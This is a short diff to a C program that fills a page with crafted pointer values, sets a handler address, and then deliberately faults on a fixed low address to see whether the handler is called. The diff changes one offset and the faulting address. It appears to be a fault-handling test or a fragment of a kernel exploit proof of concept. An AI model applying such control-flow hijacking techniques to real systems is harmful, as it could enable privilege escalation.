@@ -44,7 +44,7 @@ int main(void) {
     *(unsigned *)(pg + 0x3c4) = (unsigned)pg;
     *(unsigned *)(pg + 0x3c8) = (unsigned)(pg + 0xe00);
     *(unsigned *)(pg + 0x3cc) = (unsigned)(pg + 0xe80);
-    *(unsigned *)(pg + 0x68c) = (unsigned)(pg + 0x600);
+    *(unsigned *)(pg + 0x68c) = (unsigned)(pg + 0x680);
     *(unsigned *)(pg + 0x690) = (unsigned)pg;
     *(unsigned *)(pg + 0xee4) = 1;
     setfd();
@@ -60,8 +60,8 @@ int main(void) {
     act[0] = (unsigned)(pg + 0x694) + 1;
     printf("faulting now\n");
     fflush(stdout);
-    *(volatile unsigned *)0x10;
-    *(volatile unsigned *)0x10;
+    *(volatile unsigned *)0x2000;
+    *(volatile unsigned *)0x2000;
     printf("survived? called=%d\n", called);
     return 0;
 }
